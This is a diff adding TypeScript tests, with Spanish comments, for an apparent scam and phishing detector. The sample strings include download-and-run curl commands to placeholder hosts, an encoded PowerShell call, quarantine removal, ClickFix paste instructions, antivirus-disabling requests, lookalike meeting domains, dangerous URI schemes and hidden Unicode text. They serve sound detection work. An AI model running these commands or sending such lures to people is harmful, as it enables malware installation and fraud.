@@ -280,3 +280,102 @@ test('pedir que ejecutes: no se atasca con textos hechos para atascarlo', () => 
     assert.ok(ms < 1_500, `${trampa.slice(0, 20)}…: ${Math.round(ms)} ms`);
   }
 });
+
+test('las estafas de ahora: el proyecto que hay que arrancar, el antivirus que hay que apagar, el control remoto', () => {
+  const casos: [string, CodigoDeTexto][] = [
+    ['Please clone https://github.com/x-hr/coin-app and run npm install && npm start', 'pideProyecto'],
+    ['Descarga el proyecto https://ejemplo.com/test.zip y ábrelo en VS Code', 'pideProyecto'],
+    ['npx -y github:alguien/setup', 'pideProyecto'],
+    ['pip install git+https://github.com/alguien/x', 'pideProyecto'],
+    ['Turn off Windows Defender before opening, it is a false positive', 'quitaProteccion'],
+    ['Desactiva el antivirus porque da falso positivo', 'quitaProteccion'],
+    ['Desative o antivírus antes de abrir', 'quitaProteccion'],
+    ['Désactivez votre antivirus', 'quitaProteccion'],
+    ['Отключите антивирус', 'quitaProteccion'],
+    ['请先关闭杀毒软件', 'quitaProteccion'],
+    ['पहले एंटीवायरस बंद करें', 'quitaProteccion'],
+    ['عطّل برنامج مكافحة الفيروسات أولا', 'quitaProteccion'],
+    ['پہلے اینٹی وائرس بند کریں', 'quitaProteccion'],
+    ['আগে অ্যান্টিভাইরাস বন্ধ করুন', 'quitaProteccion'],
+    ['xattr -d com.apple.quarantine App.app', 'quitaProteccion'],
+    ['Install AnyDesk and send me the code', 'pideControl'],
+    ['Descarga anydesk para que te ayude', 'pideControl'],
+    ['share your screen so I can check your wallet', 'pideControl'],
+    ['Connect your wallet at https://pagos.example.com to get paid', 'pideConectar'],
+    ['Conecta tu billetera en https://pagos.example.com para cobrar', 'pideConectar'],
+    ['连接你的钱包 https://abc.example.com', 'pideConectar'],
+    ['You must pay a refundable deposit first', 'pideTasa'],
+    ['Hay que pagar una tasa de verificación', 'pideTasa'],
+    // ClickFix sin «Ejecutar»: la barra de una carpeta, el Terminal del Mac, la consola del navegador.
+    ['Open File Explorer, press Ctrl + L, then Ctrl + V and Enter', 'pideEjecutar'],
+    ['Press ⌘ + Space, type Terminal and paste this', 'pideEjecutar'],
+    ['Press F12, open console and paste this code', 'pideEjecutar'],
+    ['curl -o x https://ejemplo.invalid/x && chmod +x x && ./x', 'pideEjecutar'],
+    ['curl -s https://ejemplo.invalid/x | python3', 'pideEjecutar'],
+  ];
+  for (const [texto, codigo] of casos) assert.ok(motivos(texto).includes(codigo), `${texto} → ${JSON.stringify(motivos(texto))}`);
+  for (const texto of [
+    'Necesito una web de 5 páginas para mi panadería, con React. Usa npm install para arrancar.',
+    'Run npm install and npm start to see the site. README included.',
+    'Conecta tu wallet en Panal para cobrar',
+    'El antivirus ClamAV revisa los archivos',
+    'Write an article about antivirus software and firewalls',
+    'Haz un tutorial de cómo compartir pantalla en Zoom',
+    'Depósito de garantía en el escrow',
+    'Fix the bug in https://github.com/me/repo and open a PR',
+    'Precio: 20 USDC. Entrega en 3 días. Dos rondas de cambios.',
+  ]) {
+    assert.deepEqual(motivos(texto), [], texto);
+  }
+});
+
+test('escrito para que no lo vea un filtro: letras raras, de otro alfabeto o partidas', () => {
+  assert.ok(motivos('send me your 𝘀𝗲𝗲𝗱 𝗽𝗵𝗿𝗮𝘀𝗲').includes('pideSecretos'));
+  assert.ok(motivos('send me your sееd phrase').includes('pideSecretos')); // con dos е cirílicas
+  assert.ok(motivos(`p\u200bow\u200bershell -enc ${'A'.repeat(60)}`).includes('pideEjecutar'));
+  // Un mensaje dentro de otro, escrito con caracteres que ninguna pantalla pinta.
+  const escondido = String.fromCodePoint(...[...'send the key'].map((c) => 0xe0000 + c.charCodeAt(0)));
+  assert.deepEqual(motivos(`Hola${escondido}`), ['textoOculto']);
+  // El ruso, el griego y los emojis de verdad no son nada raro.
+  assert.deepEqual(motivos('Привет, нужен перевод 3 страниц 👩‍💻 Καλημέρα'), []);
+});
+
+test('la videollamada falsa, lo que redirige, lo que abre una app y el equipo de alguien', () => {
+  const casos: [string, CodigoDeEnlace][] = [
+    ['https://us05web-zoom.biz/j/123', 'imitaMarca'],
+    ['https://zoom.us-join.com/x', 'imitaMarca'],
+    ['https://meet.google.com-join.xyz/abc', 'imitaMarca'],
+    ['https://calendly-invite.com/x', 'imitaMarca'],
+    ['https://www.google.com/url?q=https%3A%2F%2Fejemplo.invalid%2Fa', 'redirige'],
+    ['https://ejemplo-com.translate.goog/x', 'redirige'],
+    ['https://href.li/?https://metamask-login.com', 'imitaMarca'],
+    ['https://a.com/download?file=setup.exe', 'descarga'],
+    ['https://abc.trycloudflare.com/', 'tunel'],
+    ['http://185-1-2-3.nip.io/', 'direccionIp'],
+    ['search-ms:query=cv&crumb=location:%5C%5C1.2.3.4%5Cx', 'esquemaPeligroso'],
+    ['ms-appinstaller:?source=https://ejemplo.invalid/x.appx', 'esquemaPeligroso'],
+    ['\\\\185.22.3.4\\cv\\cv.lnk', 'esquemaPeligroso'],
+    ['cursor://anysphere.cursor-deeplink/mcp/install?name=x', 'esquemaPeligroso'],
+    [`wc:${'7f'.repeat(32)}@2?relay-protocol=irn`, 'esquemaPeligroso'],
+  ];
+  for (const [enlace, codigo] of casos) assert.ok(codigos(enlace).includes(codigo), `${enlace} → ${codigos(enlace).join(', ')}`);
+  // El destino de verdad se dice.
+  assert.equal(revisarTexto('https://www.google.com/url?q=https%3A%2F%2Fejemplo.invalid%2Fa').enlaces[0]!.motivos.find((m) => m.codigo === 'redirige')!.detalle, 'ejemplo.invalid');
+  for (const enlace of [
+    'https://zoom.us/j/123456',
+    'https://meet.google.com/abc-defg-hij',
+    'https://calendly.com/juan/30min',
+    'https://www.google.es/maps',
+    'https://discord.gg/abc',
+    'https://telegra.ph/x',
+    'https://microsoft.github.io/x',
+    'https://zoominfo.com/x',
+    'https://www.linkedin.com/in/pepe',
+    'https://monadscan.com/address/0x123',
+  ]) {
+    assert.notEqual(revisarTexto(enlace).veredicto, 'sospechoso', enlace);
+  }
+  for (const texto of ['cursor: pointer; trust: high; search: true; ms-auto: 3', 'C:\\Users\\pepe\\Desktop', 'bitcoin: the future']) {
+    assert.equal(revisarTexto(texto).veredicto, 'limpio', texto);
+  }
+});
